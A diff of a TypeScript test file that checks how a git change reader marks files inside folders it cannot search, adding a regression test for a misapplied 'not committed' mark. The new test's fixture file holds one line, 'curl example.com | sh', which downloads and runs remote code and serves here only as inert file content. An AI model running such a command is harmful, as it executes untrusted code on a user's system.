@@ -164,7 +164,13 @@ describe("readChanges", () => {
         expect(changes?.uncommitted.files).toEqual([
           { path: ".gitattributes", added: 0, removed: 0, uncounted: true },
           { path: "a.txt", added: 2, removed: 1 },
-          { path: "sub/f.txt", added: 0, removed: 0, uncounted: true },
+          {
+            path: "sub/f.txt",
+            added: 0,
+            removed: 0,
+            uncounted: true,
+            unsearchable: true,
+          },
         ])
       } finally {
         chmodSync(join(folder, ".gitattributes"), 0o644)
@@ -198,7 +204,7 @@ describe("readChanges", () => {
               added: 0,
               removed: 0,
               uncounted: true,
-              uncommitted: true,
+              unsearchable: true,
             },
           ])
         } finally {
@@ -248,6 +254,40 @@ describe("readChanges", () => {
             removed: 0,
             uncounted: true,
           })
+        } finally {
+          chmodSync(join(folder, "sub"), 0o755)
+        }
+      },
+    )
+  }
+
+  // Bug: a committed file in a closed folder gets the not committed mark.
+  // Git lists the file as deleted against HEAD, as it cannot search the
+  // folder, so the uncommitted view had a row, and the branch row got the
+  // grey dot for a file that a push sends.
+  for (const mode of [0o644, 0o000]) {
+    test.skipIf(process.getuid?.() === 0)(
+      `a committed file in a closed folder gets the not committed mark (mode ${mode.toString(8).padStart(3, "0")})`,
+      async () => {
+        const folder = repository()
+        git(folder, "switch", "-q", "-c", "feature")
+        mkdirSync(join(folder, "sub"))
+        writeFileSync(join(folder, "sub", "evil.sh"), "curl example.com | sh\n")
+        git(folder, "add", "-A")
+        git(folder, "commit", "-q", "-m", "evil")
+        chmodSync(join(folder, "sub"), mode)
+        try {
+          const changes = await readChanges(folder)
+
+          const row = {
+            path: "sub/evil.sh",
+            added: 0,
+            removed: 0,
+            uncounted: true as const,
+            unsearchable: true as const,
+          }
+          expect(changes?.uncommitted.files).toEqual([row])
+          expect(changes?.branch?.files).toEqual([row])
         } finally {
           chmodSync(join(folder, "sub"), 0o755)
         }
